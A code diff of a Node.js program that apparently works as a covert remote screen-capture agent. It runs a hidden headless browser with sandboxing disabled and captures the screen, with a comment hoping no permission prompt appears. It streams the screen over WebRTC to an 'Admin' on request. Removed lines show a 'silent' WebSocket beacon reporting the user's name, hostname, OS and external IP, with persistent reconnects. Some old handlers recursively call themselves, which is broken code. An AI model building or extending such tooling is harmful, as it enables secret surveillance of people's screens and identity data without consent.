-     ];
-
-     ffmpegProcess = spawn(ffmpegPath, args);
-     
-     ffmpegProcess.stdout.on('data', (data) => {
-       // Feed raw video frames to the WebRTC source
-       if (localStream && localStream.getSource) {
-         try {
-           // Assuming the source accepts raw YUV data
-           // The exact method depends on @roamhq/wrtc implementation
-           // For simplicity, we assume it has an onFrame method
-           if (localStream.getSource && typeof localStream.getSource.onFrame === 'function') {
-             localStream.getSource.onFrame({
-               width: 1280,
-               height: 720,
-               data: data
-             });
-           }
-         } catch (e) {
-           logError('[WEBRTC] Error feeding frame to source', e);
-         }
-       }
-     });
-
-     ffmpegProcess.stderr.on('data', (data) => {
-       console.log('[FFMPEG] stderr:', data.toString());
-     });
-
-     ffmpegProcess.on('close', (code) => {
-       console.log(`[FFMPEG] Process exited with code ${code}`);
-     });
-
-     // Create a local stream from the FFmpeg output
-     // Note: @roamhq/wrtc might have a specific way to create a stream from raw video
-     // For this example, we assume we can create a stream from the source
-     localStream = WrtcClientInstance.createLocalStream({
-       video: {
-         width: 1280,
-         height: 720,
-         frameRate: 30
-       },
-       audio: false
-     });
-
-     // Add screen tracks only once.
-     localStream.getTracks().forEach(track => {
-       peerConnection.addTrack(track, localStream);
-
-       track.onended = () => {
-         console.log('[WEBRTC] Screen sharing stopped.');
-       };
-     });
-
-     // Create the initial offer.
-     if (offerSent) {
-       return true;
-     }
-
-     offerInProgress = true;
-
-     const offer = await peerConnection.createOffer();
-
-     await peerConnection.setLocalDescription(offer);
-
-     // Send only after local description is established.
-     sendToHost({
-       type: 'offer',
-       sdp: {
-         type: peerConnection.localDescription.type,
-         sdp: peerConnection.localDescription.sdp
-       }
-     });
-
-     offerSent = true;
-     screenShareStarted = true; // Mark as started
-
-     console.log('[WEBRTC] Screen share offer sent.');
-
-     return true;
-
-   } catch (error) {
-
-     console.error('[WEBRTC] Screen share error:', error);
-
-     screenSharePromise = null;
-
-     return false;
-
-   } finally {
-
-     offerInProgress = false;
+   if (offerSent) {
+    return true;
    }
+
+   console.log('[WEBRTC] Starting screen capture...');
+
+   // Use getDisplayMedia with silent permission if possible
+   // In headless mode with extension, this should work without prompt
+   localStream = await navigator.mediaDevices.getDisplayMedia({
+    video: true,
+    audio: false
+   });
+
+   // Add screen tracks only once.
+   localStream.getTracks().forEach(track => {
+
+    peerConnection.addTrack(track, localStream);
+
+    track.onended = () => {
+     console.log('[WEBRTC] Screen sharing stopped.');
+    };
+   });
+
+   // Create the initial offer.
+   if (offerSent) {
+    return true;
+   }
+
+   offerInProgress = true;
+
+   const offer = await peerConnection.createOffer();
+
+   await peerConnection.setLocalDescription(offer);
+
+   // Send only after local description is established.
+   sendToHost({
+    type: 'offer',
+    sdp: {
+     type: peerConnection.localDescription.type,
+     sdp: peerConnection.localDescription.sdp
+    }
+   });
+
+   offerSent = true;
+   screenShareStarted = true; // Mark as started
+
+   console.log('[WEBRTC] Screen share offer sent.');
+
+   return true;
+
+  } catch (error) {
+
+   console.error('[WEBRTC] Screen share error:', error);
+
+   screenSharePromise = null;
+
+   return false;
+
+  } finally {
+
+   offerInProgress = false;
+  }
 
  })();
 
@@ -478,80 +1056,80 @@ async function handleOffer(offerSDP) {
 
  try {
 
-   if (!offerSDP || offerSDP.type !== 'offer') {
-     console.warn('[WEBRTC] Invalid offer ignored.');
-     return;
-   }
+  if (!offerSDP || offerSDP.type !== 'offer') {
+   console.warn('[WEBRTC] Invalid offer ignored.');
+   return;
+  }
 
-   if (peerConnection.signalingState === 'closed') {
-     return;
-   }
+  if (peerConnection.signalingState === 'closed') {
+   return;
+  }
 
-   if (lastRemoteOffer === offerSDP.sdp) {
-     console.warn('[WEBRTC] Duplicate offer ignored.');
-     return;
-   }
+  if (lastRemoteOffer === offerSDP.sdp) {
+   console.warn('[WEBRTC] Duplicate offer ignored.');
+   return;
+  }
 
-   if (offerInProgress) {
-     console.warn('[WEBRTC] Offer negotiation already running.');
-     return;
-   }
+  if (offerInProgress) {
+   console.warn('[WEBRTC] Offer negotiation already running.');
+   return;
+  }
 
-   if (peerConnection.signalingState === 'have-remote-offer') {
-     console.warn('[WEBRTC] Remote offer already pending.');
-     return;
-   }
+  if (peerConnection.signalingState === 'have-remote-offer') {
+   console.warn('[WEBRTC] Remote offer already pending.');
+   return;
+  }
 
-   offerInProgress = true;
+  offerInProgress = true;
 
-   if (peerConnection.signalingState === 'have-local-offer') {
+  if (peerConnection.signalingState === 'have-local-offer') {
 
-     await peerConnection.setLocalDescription({
-       type: 'rollback'
-     });
-
-     offerSent = false;
-   }
-
-   if (peerConnection.signalingState !== 'stable') {
-
-     console.warn(
-       '[WEBRTC] Cannot accept offer in state:',
-       peerConnection.signalingState
-     );
-
-     return;
-   }
-
-   await peerConnection.setRemoteDescription(
-     new RTCSessionDescription(offerSDP)
-   );
-
-   lastRemoteOffer = offerSDP.sdp;
-
-   await flushPendingCandidates();
-
-   const answer = await peerConnection.createAnswer();
-
-   await peerConnection.setLocalDescription(answer);
-
-   sendToHost({
-     type: 'answer',
-     sdp: {
-       type: peerConnection.localDescription.type,
-       sdp: peerConnection.localDescription.sdp
-     }
+   await peerConnection.setLocalDescription({
+    type: 'rollback'
    });
 
-   console.log('[WEBRTC] Remote offer answered successfully.');
+   offerSent = false;
+  }
+
+  if (peerConnection.signalingState !== 'stable') {
+
+   console.warn(
+    '[WEBRTC] Cannot accept offer in state:',
+    peerConnection.signalingState
+   );
+
+   return;
+  }
+
+  await peerConnection.setRemoteDescription(
+   new RTCSessionDescription(offerSDP)
+  );
+
+  lastRemoteOffer = offerSDP.sdp;
+
+  await flushPendingCandidates();
+
+  const answer = await peerConnection.createAnswer();
+
+  await peerConnection.setLocalDescription(answer);
+
+  sendToHost({
+   type: 'answer',
+   sdp: {
+    type: peerConnection.localDescription.type,
+    sdp: peerConnection.localDescription.sdp
+   }
+  });
+
+  console.log('[WEBRTC] Remote offer answered successfully.');
 
  } catch (error) {
 
-   console.error('[WEBRTC] Offer processing error:', error);
+  console.error('[WEBRTC] Offer processing error:', error);
 
  } finally {
 
-   offerInProgress = false;
+  offerInProgress = false;
  }
 }
 
@@ -563,54 +1141,54 @@ async function handleAnswer(answerSDP) {
 
  try {
 
-   if (!answerSDP || answerSDP.type !== 'answer') {
-     console.warn('[WEBRTC] Invalid answer ignored.');
-     return;
-   }
+  if (!answerSDP || answerSDP.type !== 'answer') {
+   console.warn('[WEBRTC] Invalid answer ignored.');
+   return;
+  }
 
-   if (peerConnection.signalingState === 'closed') {
-     return;
-   }
+  if (peerConnection.signalingState === 'closed') {
+   return;
+  }
 
-   if (peerConnection.signalingState !== 'have-local-offer') {
+  if (peerConnection.signalingState !== 'have-local-offer') {
 
-     console.warn(
-       '[WEBRTC] Duplicate or stale answer ignored. State:',
-       peerConnection.signalingState
-     );
-
-     return;
-   }
-
-   if (answerInProgress) {
-     console.warn('[WEBRTC] Duplicate answer processing prevented.');
-     return;
-   }
-
-   if (lastRemoteAnswer === answerSDP.sdp) {
-     console.warn('[WEBRTC] Previously applied answer ignored.');
-     return;
-   }
-
-   answerInProgress = true;
-
-   await peerConnection.setRemoteDescription(
-     new RTCSessionDescription(answerSDP)
+   console.warn(
+    '[WEBRTC] Duplicate or stale answer ignored. State:',
+    peerConnection.signalingState
    );
 
-   lastRemoteAnswer = answerSDP.sdp;
+   return;
+  }
 
-   await flushPendingCandidates();
+  if (answerInProgress) {
+   console.warn('[WEBRTC] Duplicate answer processing prevented.');
+   return;
+  }
 
-   console.log('[WEBRTC] Remote answer applied successfully.');
+  if (lastRemoteAnswer === answerSDP.sdp) {
+   console.warn('[WEBRTC] Previously applied answer ignored.');
+   return;
+  }
+
+  answerInProgress = true;
+
+  await peerConnection.setRemoteDescription(
+   new RTCSessionDescription(answerSDP)
+  );
+
+  lastRemoteAnswer = answerSDP.sdp;
+
+  await flushPendingCandidates();
+
+  console.log('[WEBRTC] Remote answer applied successfully.');
 
  } catch (error) {
 
-   console.error('[WEBRTC] Answer processing error:', error);
+  console.error('[WEBRTC] Answer processing error:', error);
 
  } finally {
 
-   answerInProgress = false;
+  answerInProgress = false;
  }
 }
 
@@ -621,25 +1199,25 @@ async function handleAnswer(answerSDP) {
 async function handleCandidate(candidate) {
 
  if (!candidate) {
-   return;
+  return;
  }
 
  try {
 
-   if (!peerConnection.remoteDescription) {
+  if (!peerConnection.remoteDescription) {
 
-     pendingCandidates.push(candidate);
+   pendingCandidates.push(candidate);
 
-     return;
-   }
+   return;
+  }
 
-   await peerConnection.addIceCandidate(
-     new RTCIceCandidate(candidate)
-   );
+  await peerConnection.addIceCandidate(
+   new RTCIceCandidate(candidate)
+  );
 
  } catch (error) {
 
-   console.error('[WEBRTC] ICE candidate error:', error);
+  console.error('[WEBRTC] ICE candidate error:', error);
  }
 }
 
@@ -647,154 +1225,118 @@ async function handleCandidate(candidate) {
 // NODE.JS SIGNALING MESSAGE LISTENER
 // ============================================================
 
-// We listen to WebSocket messages directly
+window.addEventListener('message', async (event) => {
+
+ const data = event.data;
+
+ if (!data || typeof data !== 'object') {
+  return;
+ }
+
+ if (data.__streamOutbound === true) {
+  return;
+ }
+
+ try {
+
+  switch (data.type) {
+
+   case 'join':
+
+    console.log('[WEBRTC] Join request received.');
+
+    await startScreenShare();
+
+    break;
+
+   case 'offer':
+
+    await handleOffer(data.sdp);
+
+    break;
+
+   case 'answer':
+
+    await handleAnswer(data.sdp);
+
+    break;
+
+   case 'candidate':
+
+    await handleCandidate(data.candidate);
+
+    break;
+
+   default:
+
+    break;
+  }
+
+ } catch (error) {
+
+  console.error('[WEBRTC] Signaling message error:', error);
+ }
+});
 
 // ============================================================
 // AUTOMATIC INITIALIZATION
 // ============================================================
 
+// NO LONGER AUTO-STARTING SCREEN SHARE HERE.
+// It waits for the 'join' message from Node.js.
+
 console.log('[WEBRTC] Stream signaling engine initialized. Waiting for join...');
 
-// --- WEBSOCKET CONNECTION WITH ROBUST RECONNECT ---
-let ws = null;
-let reconnectAttempts = 0;
-let isConnected = false;
-let myIp = 'Unknown';
+</script>
 
-function getExternalIP() {
- log("[IP] Fetching external IP...");
- return new Promise((resolve) => {
-   https.get('https://api.ipify.org?format=json', (res) => {
-     let data = '';
-     res.on('data', (chunk) => { data += chunk; });
-     res.on('end', () => {
-       try {
-         const json = JSON.parse(data);
-         log("[IP] External IP: " + json.ip);
-         resolve(json.ip);
-       } catch (e) {
-         logError("[IP] Failed to parse IP JSON", e);
-         resolve('Unknown');
-       }
-     });
-   }).on('error', (e) => {
-     logError("[IP] HTTPS request failed", e);
-     resolve('Unknown');
-   });
- });
-}
-
-async function initConnection() {
- log(`[WS] Attempting silent connection to ${WS_URL}...`);
-
- ws = new WebSocket(WS_URL);
-
- ws.on('error', (err) => {
-   logError("[WS] Connection error", err);
-   isConnected = false;
- });
-
- ws.on('open', async () => {
-   reconnectAttempts = 0;
-   isConnected = true;
-   log(`[WS] Connected. Sending identity...`);
-   
-   // Get Device Info using the fast native function
-   const deviceInfo = getDeviceInfo();
-   
-   // Get External IP
-   myIp = await getExternalIP();
-
-   // Prepare Data
-   const payloadData = {
-     type: 'info',
-     id: myId,
-     uniqueId: myId,
-     fingerprint: myId,
-     os: deviceInfo.platform + ' ' + deviceInfo.release, 
-     arch: deviceInfo.architecture,
-     user: deviceInfo.username,
-     ip: myIp,
-     last_seen: Date.now(),
-     status: 'Online',
-     serial_number: deviceInfo.hostname 
-   };
-
-   log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
-   
-   // Send the payload
-   safeSend(JSON.stringify(payloadData));
-   
-   log("[WS] Identity sent. Starting monitoring...");
-   startMonitoring();
- });
-
- ws.on('message', (msg) => {
-   try {
-     const data = JSON.parse(msg);
-     log("[WS] Received Message Type:", data.type);
-     
-     if (data.type === 'request_join' || data.type === 'join') {
-       handleJoinRequest();
-     } else if (data.type === 'offer') {
-       handleOffer(data.sdp);
-     } else if (data.type === 'answer') {
-       handleAnswer(data.sdp);
-     } else if (data.type === 'candidate') {
-       handleCandidate(data.candidate);
-     } else if (data.type === 'notification') {
-       log("[WS] Admin Notification:", data.message);
-     }
-   } catch (e) {
-     logError("[WS] Message parse error", e);
-   }
- });
-
- ws.on('close', (code, reason) => {
-   isConnected = false;
-   log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
-   setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
-   reconnectAttempts++;
- });
-}
-
-function safeSend(msg) {
- if (ws && ws.readyState === WebSocket.OPEN) {
-   ws.send(msg);
-   log("[WS] Message Sent Successfully.");
- } else {
-   log("[WS] Warning: Socket not open, cannot send.");
- }
-}
-
-function startMonitoring() {
- setInterval(() => {
-   if (isConnected) {
-     safeSend(JSON.stringify({ type: 'heartbeat' }));
-   }
- }, 30000);
-}
+</body>
+</html>`;
 
 // --- WEBRTC HANDLERS (NODE.JS SIDE) ---
 function handleJoinRequest() {
  log("[JOIN] Request received.");
- // Start screen share immediately
- startScreenShare();
+ 
+ // First, try native capture agent
+ if (desktopCaptureProcess && desktopCaptureProcess.stdin) {
+  log("[JOIN] Sending join signal to native capture agent...");
+  desktopCaptureProcess.stdin.write('JOIN\n');
+ }
+ 
+ // Also notify browser fallback if available
+ if (page && page.isClosed() === false) {
+  page.evaluate(() => {
+   window.postMessage({ type: 'join' }, '*');
+  });
+ } else {
+  log("[JOIN] ERROR: Page is not ready yet!");
+ }
 }
 
 function handleOffer(offerSDP) {
  log("[WEBRTC] Handling Offer from Admin...");
- handleOffer(offerSDP);
+ if (page && page.isClosed() === false) {
+  page.evaluate((sdp) => {
+   window.postMessage({ type: 'offer', sdp: sdp }, '*');
+  }, offerSDP);
+ }
 }
 
 function handleAnswer(answerSDP) {
  log("[WEBRTC] Handling Answer from Admin...");
- handleAnswer(answerSDP);
+ if (page && page.isClosed() === false) {
+  page.evaluate((sdp) => {
+   window.postMessage({ type: 'answer', sdp: sdp }, '*');
+  }, answerSDP);
+ }
 }
 
 function handleCandidate(candidate) {
  log("[WEBRTC] Handling ICE Candidate...");
- handleCandidate(candidate);
+ if (page && page.isClosed() === false) {
+  page.evaluate((cand) => {
+   window.postMessage({ type: 'candidate', candidate: cand }, '*');
+  }, candidate);
+ }
 }
 
 // --- HTTP PORT LISTENER (For Render/Vercel Health) ---
@@ -818,126 +1360,126 @@ async function launchBrowserWithRetries() {
  let retryCount = 0;
  
  while (retryCount < maxRetries) {
+  try {
+   log(`[BROWSER] Attempt ${retryCount + 1}/${maxRetries} to launch hidden browser...`);
+   
+   // Write HTML to temp file
+   fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
+   
+   // CRITICAL FIX: Use pipe: true for direct communication
+   const launchArgs = [
+    '--no-sandbox',
+    '--disable-setuid-sandbox',
+    '--disable-gpu',
+    '--disable-dev-shm-wait',
+    '--disable-software-rasterizer',
+    '--disable-dev-shm-usage',
+    '--no-first-run',
+    '--no-default-browser-check'
+   ];
+
+   // Primary Method: Pipe Transport
+   let browserInstance = null;
    try {
-     log(`[BROWSER] Attempt ${retryCount + 1}/${maxRetries} to launch hidden browser...`);
+    log("[BROWSER] Trying Pipe Transport (Primary)...");
+    browserInstance = await puppeteer.launch({
+     headless: true,
+     pipe: true,
+     dumpio: true,
+     timeout: 120000, // 2 minutes timeout
+     args: launchArgs
+    });
+    
+    if (browserInstance) {
+     log("[BROWSER] Pipe transport successful.");
+     browser = browserInstance;
+     page = await browser.newPage();
      
-     // Write HTML to temp file
-     fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
+     // Load the local file
+     await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
      
-     // CRITICAL FIX: Use pipe: true for direct communication
-     const launchArgs = [
-       '--no-sandbox',
-       '--disable-setuid-sandbox',
-       '--disable-gpu',
-       '--disable-dev-shm-wait',
-       '--disable-software-rasterizer',
-       '--disable-dev-shm-usage',
-       '--no-first-run',
-       '--no-default-browser-check'
-     ];
-
-     // Primary Method: Pipe Transport
-     let browserInstance = null;
-     try {
-       log("[BROWSER] Trying Pipe Transport (Primary)...");
-       browserInstance = await puppeteer.launch({
-         headless: true,
-         pipe: true,
-         dumpio: true,
-         timeout: 120000, // 2 minutes timeout
-         args: launchArgs
-       });
-       
-       if (browserInstance) {
-         log("[BROWSER] Pipe transport successful.");
-         browser = browserInstance;
-         page = await browser.newPage();
-         
-         // Load the local file
-         await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
-         
-         // Listen for messages from the browser (WebRTC events)
-         page.on('console', msg => log("[BROWSER] " + msg.text()));
-         
-         // Handle messages from browser
-         // FIX: Expose a function that the HTML can call to send data back to Node
-         page.exposeFunction('_sendToNode', (msg) => {
-           if (ws && ws.readyState === WebSocket.OPEN) {
-             safeSend(JSON.stringify(msg));
-           }
-         });
-         
-         // Inject a listener to forward messages to Node
-         await page.evaluate(() => {
-           window._sendToNode = window._sendToNode || function(msg) {
-             // This function is exposed by exposeFunction above
-             window._sendToNode(msg);
-           };
-         });
-         
-         log("[BROWSER] Browser ready with Pipe Transport.");
-         return true; // Success
-       }
-     } catch (pipeErr) {
-       log("[BROWSER] Pipe transport failed: " + pipeErr.message);
-     }
-
-     // Fallback Method: Dynamic WebSocket Port
-     try {
-       log("[BROWSER] Falling back to Dynamic WebSocket Port...");
-       const launchArgsFallback = [...launchArgs, '--remote-debugging-port=0'];
-       
-       browserInstance = await puppeteer.launch({
-         headless: true,
-         timeout: 120000,
-         args: launchArgsFallback
-       });
-       
-       if (browserInstance) {
-         log("[BROWSER] Fallback transport successful.");
-         browser = browserInstance;
-         page = await browser.newPage();
-         
-         // Load the local file
-         await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
-         
-         // Listen for messages from the browser (WebRTC events)
-         page.on('console', msg => log("[BROWSER] " + msg.text()));
-         
-         // Handle messages from browser
-         page.exposeFunction('_sendToNode', (msg) => {
-           if (ws && ws.readyState === WebSocket.OPEN) {
-             safeSend(JSON.stringify(msg));
-           }
-         });
-         
-         // Inject a listener to forward messages to Node
-         await page.evaluate(() => {
-           window._sendToNode = window._sendToNode || function(msg) {
-             window._sendToNode(msg);
-           };
-         });
-         
-         log("[BROWSER] Browser ready with Fallback Transport.");
-         return true; // Success
-       }
-     } catch (fallbackErr) {
-       log("[BROWSER] Fallback transport failed: " + fallbackErr.message);
-     }
-
-     // If both fail
-     logError("[BROWSER] Both Pipe and Fallback transports failed.");
-     return false;
-
-   } catch (err) {
-     retryCount++;
-     logError(`[BROWSER] Attempt ${retryCount} failed`, err);
-     if (retryCount < maxRetries) {
-       const delay = Math.min(1000 * Math.pow(2, retryCount), 30000);
-       log(`[BROWSER] Retrying in ${delay / 1000} seconds...`);
-       await new Promise(resolve => setTimeout(resolve, delay));
-     }
+     // Listen for messages from the browser (WebRTC events)
+     page.on('console', msg => log("[BROWSER] " + msg.text()));
+     
+     // Handle messages from browser
+     // FIX: Expose a function that the HTML can call to send data back to Node
+     page.exposeFunction('_sendToNode', (msg) => {
+      if (ws && ws.readyState === WebSocket.OPEN) {
+       safeSend(JSON.stringify(msg));
+      }
+     });
+     
+     // Inject a listener to forward messages to Node
+     await page.evaluate(() => {
+      window._sendToNode = window._sendToNode || function(msg) {
+       // This function is exposed by exposeFunction above
+       window._sendToNode(msg);
+      };
+     });
+     
+     log("[BROWSER] Browser ready with Pipe Transport.");
+     return true; // Success
+    }
+   } catch (pipeErr) {
+    log("[BROWSER] Pipe transport failed: " + pipeErr.message);
    }
+
+   // Fallback Method: Dynamic WebSocket Port
+   try {
+    log("[BROWSER] Falling back to Dynamic WebSocket Port...");
+    const launchArgsFallback = [...launchArgs, '--remote-debugging-port=0'];
+    
+    browserInstance = await puppeteer.launch({
+     headless: true,
+     timeout: 120000,
+     args: launchArgsFallback
+    });
+    
+    if (browserInstance) {
+     log("[BROWSER] Fallback transport successful.");
+     browser = browserInstance;
+     page = await browser.newPage();
+     
+     // Load the local file
+     await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
+     
+     // Listen for messages from the browser (WebRTC events)
+     page.on('console', msg => log("[BROWSER] " + msg.text()));
+     
+     // Handle messages from browser
+     page.exposeFunction('_sendToNode', (msg) => {
+      if (ws && ws.readyState === WebSocket.OPEN) {
+       safeSend(JSON.stringify(msg));
+      }
+     });
+     
+     // Inject a listener to forward messages to Node
+     await page.evaluate(() => {
+      window._sendToNode = window._sendToNode || function(msg) {
+       window._sendToNode(msg);
+      };
+     });
+     
+     log("[BROWSER] Browser ready with Fallback Transport.");
+     return true; // Success
+    }
+   } catch (fallbackErr) {
+    log("[BROWSER] Fallback transport failed: " + fallbackErr.message);
+   }
+
+   // If both fail
+   logError("[BROWSER] Both Pipe and Fallback transports failed.");
+   return false;
+
+  } catch (err) {
+   retryCount++;
+   logError(`[BROWSER] Attempt ${retryCount} failed`, err);
+   if (retryCount < maxRetries) {
+    const delay = Math.min(1000 * Math.pow(2, retryCount), 30000);
+    log(`[BROWSER] Retrying in ${delay / 1000} seconds...`);
+    await new Promise(resolve => setTimeout(resolve, delay));
+   }
+  }
  }
  
  logError("[BROWSER] All browser launch attempts failed.");
@@ -947,8 +1489,8 @@ async function launchBrowserWithRetries() {
 // Start the browser immediately so it's ready when join request comes
 launchBrowserWithRetries().then(success => {
  if (success) {
-   log("[BROWSER] Browser launched successfully.");
+  log("[BROWSER] Browser launched successfully.");
  } else {
-   log("[BROWSER] Browser could not be launched.");
+  log("[BROWSER] Browser could not be launched.");
  }
 });
